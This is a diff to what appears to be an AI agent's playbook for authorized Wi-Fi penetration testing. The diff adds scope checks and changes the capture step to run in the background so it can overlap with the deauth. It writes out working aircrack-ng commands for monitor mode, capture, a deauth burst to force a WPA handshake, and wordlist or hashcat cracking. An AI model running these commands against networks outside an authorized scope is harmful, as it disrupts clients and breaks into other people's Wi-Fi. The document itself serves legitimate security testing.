@@ -11,18 +11,32 @@ mode and packet injection, attached and selected in the Targets/adapter picker.
 ## Workflow
 
 1. **Identify the adapter and target.**
-   - `iw dev` — list wireless interfaces.
+   - `iw dev` — list wireless interfaces (or use the adapter already selected in Settings).
    - `airmon-ng check kill` — stop processes that interfere with monitor mode.
+   - Confirm the target SSID/BSSID is a Target tagged with scope type "Wireless" before doing
+     anything else — don't survey-then-guess which network is in scope.
 2. **Enable monitor mode.**
    - `airmon-ng start <iface>` — e.g. `airmon-ng start wlan1`, producing `wlan1mon`.
 3. **Survey for the target AP.**
-   - `airodump-ng <mon-iface>` — note the BSSID and channel of the authorized target.
-4. **Capture on the target channel only.**
-   - `airodump-ng -c <channel> --bssid <bssid> -w capture <mon-iface>`
-5. **Encourage a handshake (optional, only against the authorized AP/clients).**
-   - `aireplay-ng -0 5 -a <bssid> <mon-iface>` — deauth burst to force a reconnect/handshake.
-6. **Confirm the handshake was captured.**
-   - `aircrack-ng capture-01.cap` — reports "1 handshake" if successful.
+   - `airodump-ng <mon-iface>` runs indefinitely and its live screen can't be read turn-by-turn —
+     bound it and read its written output back instead:
+     `timeout 20 airodump-ng -w survey <mon-iface>` then `cat survey-01.csv` (the CSV is always
+     written alongside the .cap when `-w` is given, regardless of what the live screen shows).
+   - Note the BSSID and channel of the authorized target from that CSV.
+4. **Start capture on the target channel only, in the background.**
+   - Each tool call here runs one command and waits for it to exit, so a capture that needs to
+     overlap with a deauth burst has to be backgrounded explicitly, not just run first:
+     `nohup airodump-ng -c <channel> --bssid <bssid> -w capture <mon-iface> > /dev/null 2>&1 & echo "capture pid $!"`
+   - This returns immediately with the backgrounded process's PID — note it for step 6.
+5. **Send a deauth burst while the capture is still running.**
+   - `aireplay-ng -0 5 -a <bssid> <mon-iface>` — this runs in the foreground (normally, a few
+     seconds) and completes on its own while the backgrounded capture from step 4 keeps listening.
+   - Against an authorized AP/clients only — never a BSSID outside the written scope.
+6. **Give it a moment, then stop the capture and check the result.**
+   - `sleep 15` (lets a reassociation/handshake land after the deauth), then
+     `kill <pid-from-step-4>` to stop airodump-ng cleanly.
+   - `aircrack-ng capture-01.cap` — reports "1 handshake" if successful. If not, repeat steps 4-6
+     with a longer wait before concluding it failed.
 7. **Attempt to crack it against a wordlist.**
    - `aircrack-ng -w <wordlist.txt> -b <bssid> capture-01.cap`
    - For GPU-accelerated cracking, convert and use hashcat instead:
